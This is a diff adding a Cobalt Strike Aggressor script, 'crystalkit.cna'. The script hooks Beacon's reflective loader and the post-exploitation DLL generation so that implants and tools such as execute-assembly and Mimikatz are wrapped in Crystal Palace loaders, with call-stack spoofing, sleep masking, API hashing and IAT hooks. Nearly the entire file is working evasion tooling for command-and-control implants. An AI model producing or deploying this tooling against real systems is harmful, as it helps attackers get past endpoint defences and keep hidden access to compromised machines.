@@ -1,0 +1,169 @@
+# crystalkit.cna — Crystal Palace post-ex evasion for Cobalt Strike
+#
+# Load via: Script Manager → Load → crystalkit.cna  (run on the teamserver host)
+#
+# Once loaded, two hooks fire automatically:
+#   BEACON_RDLL_GENERATE  — replaces the Beacon reflective loader with a
+#                           Crystal Palace PICO (ror13 API resolution, Draugr
+#                           call-stack spoofing, XOR sleep mask, IAT hooks).
+#   POSTEX_RDLL_GENERATE  — wraps every post-ex DLL (execute-assembly, DLLSPAWN,
+#                           etc.) with the post-ex Crystal Palace loader
+#                           (strings-mode smart pointers, dll_args from CS).
+#
+# Prerequisites
+# ─────────────────────────────────────────────────────────────────────────────
+# 1. CRYSTAL_PALACE_HOME must point at the Crystal Palace dist/ directory
+#    (the one that contains crystalpalace.jar and the 'link' wrapper).
+#    Set it before starting the CS teamserver:
+#        export CRYSTAL_PALACE_HOME=/opt/crystalpalace/dist
+#    Or hard-code the path in the $CRYSTALKIT_CP_HOME block below.
+#
+# 2. Build the loader objects on the teamserver host before loading this script:
+#        make -C <repo>/crystal-kit-cobalt/loader all
+#        make -C <repo>/crystal-kit-cobalt/postex-loader all
+#
+# Crystal Palace dist:  https://tradecraftgarden.org/download/cpdist-latest.tgz
+# Upstream Crystal-Kit: https://github.com/rasta-mouse/Crystal-Kit
+
+# ─────────────────────────────────────────────────────────────────────────────
+# Optional: hard-code the Crystal Palace home if it is not in the environment.
+# Uncomment and set the path below.
+# ─────────────────────────────────────────────────────────────────────────────
+# global('$CRYSTALKIT_CP_HOME');
+# $CRYSTALKIT_CP_HOME = "/opt/crystalpalace/dist";
+
+# ─────────────────────────────────────────────────────────────────────────────
+# Internal helpers
+# ─────────────────────────────────────────────────────────────────────────────
+
+sub _cp_home {
+    local('$h');
+    $h = systemProperties("CRYSTAL_PALACE_HOME");
+    if (($h is $null) || ($h eq "")) {
+        $h = $CRYSTALKIT_CP_HOME;
+    }
+    if (($h is $null) || ($h eq "")) {
+        show_message(
+            "crystalkit.cna: CRYSTAL_PALACE_HOME is not set.\n" .
+            "Set it in the environment before starting the CS teamserver,\n" .
+            "or hard-code the path in crystalkit.cna (\$CRYSTALKIT_CP_HOME)."
+        );
+        return $null;
+    }
+    return $h;
+}
+
+# Invoke the Crystal Palace 'link' CLI and return the resulting PICO bytes.
+#   $1 = spec file path (absolute)
+#   $2 = DLL bytes
+#   $3 = $GMH hex address string, or $null if the spec does not use it
+#   $4 = $GPA hex address string, or $null if the spec does not use it
+sub _link_pico {
+    local('$spec $dll_bytes $gmh $gpa $home $build $tmp_dll $tmp_out $cmd $fh $pico');
+    $spec      = $1;
+    $dll_bytes = $2;
+    $gmh       = $3;
+    $gpa       = $4;
+
+    $home = _cp_home();
+    if ($home is $null) { return ""; }
+
+    # Use a build/ directory next to this .cna file for temp files
+    $build   = script_resource("build");
+    $tmp_dll = $build . "/tmp_input.dll";
+    $tmp_out = $build . "/tmp_output.bin";
+
+    [new java.io.File($build)] mkdirs();
+
+    # Write DLL bytes to temp file
+    $fh = openf(">" . $tmp_dll);
+    writeb($fh, $dll_bytes);
+    closef($fh);
+
+    # Build the link command
+    $cmd = "\"" . $home . "/link\" \"" . $spec . "\" \"" . $tmp_dll . "\" \"" . $tmp_out . "\"";
+    if (!($gmh is $null) && ($gmh ne "")) {
+        $cmd = $cmd . " \$GMH=" . $gmh;
+    }
+    if (!($gpa is $null) && ($gpa ne "")) {
+        $cmd = $cmd . " \$GPA=" . $gpa;
+    }
+
+    println("[crystalkit] " . $cmd);
+    exec($cmd);
+
+    if (-e $tmp_out) {
+        $fh   = openf($tmp_out);
+        $pico = readb($fh, -1);
+        closef($fh);
+        # Remove temp output so a stale file is never returned on the next call
+        [new java.io.File($tmp_out)] delete();
+        return $pico;
+    }
+
+    show_message(
+        "crystalkit.cna: Crystal Palace linker did not produce output.\n" .
+        "Spec: " . $spec . "\n" .
+        "Check that CRYSTAL_PALACE_HOME is set and loader objects are built."
+    );
+    return "";
+}
+
+# ─────────────────────────────────────────────────────────────────────────────
+# Hook: BEACON_RDLL_GENERATE — wrap the Beacon reflective loader (Use case A)
+#
+# CS calls this hook instead of using the default reflective DLL loader.
+# Parameters: $1=arch  $2=dll_bytes  $3=GMH_address  $4=GPA_address
+# Return:     PICO bytes to use as the reflective loader; "" to use default.
+#
+# The main loader/loader.spec uses  dfr "resolve" "ror13"  — no smart pointer
+# patching needed — so $GMH and $GPA are not forwarded to 'link'.
+# ─────────────────────────────────────────────────────────────────────────────
+set BEACON_RDLL_GENERATE {
+    local('$arch $dll $spec');
+    $arch = $1;
+    $dll  = $2;
+    # $3 = GMH, $4 = GPA — not required for the main ror13 loader
+
+    if ($arch ne "x64") {
+        # Crystal-Kit supports x64 only (upstream constraint)
+        return "";
+    }
+
+    $spec = script_resource("../loader/loader.spec");
+    return _link_pico($spec, $dll, $null, $null);
+}
+
+# ─────────────────────────────────────────────────────────────────────────────
+# Hook: POSTEX_RDLL_GENERATE — wrap post-ex DLLs (Use case B)
+#
+# CS calls this hook before spawning any post-ex DLL (execute-assembly,
+# DLLSPAWN, Mimikatz, etc.).
+# Parameters: $1=arch  $2=dll_bytes  $3=GMH_address  $4=GPA_address
+# Return:     PICO bytes; "" to use default injection.
+#
+# postex-loader/loader.spec uses  dfr "patch_resolve" "strings"  which
+# requires $GMH and $GPA to be patched into the PICO at link time.
+# CS provides both as hex address strings in $3 and $4.
+# ─────────────────────────────────────────────────────────────────────────────
+set POSTEX_RDLL_GENERATE {
+    local('$arch $dll $gmh $gpa $spec');
+    $arch = $1;
+    $dll  = $2;
+    $gmh  = $3;
+    $gpa  = $4;
+
+    if ($arch ne "x64") {
+        return "";
+    }
+
+    $spec = script_resource("../postex-loader/loader.spec");
+    return _link_pico($spec, $dll, $gmh, $gpa);
+}
+
+# ─────────────────────────────────────────────────────────────────────────────
+# Startup banner
+# ─────────────────────────────────────────────────────────────────────────────
+println("[crystalkit] Crystal Palace evasion kit loaded.");
+println("[crystalkit] BEACON_RDLL_GENERATE  → loader/loader.spec (ror13)");
+println("[crystalkit] POSTEX_RDLL_GENERATE  → postex-loader/loader.spec (strings + \$GMH/\$GPA)");
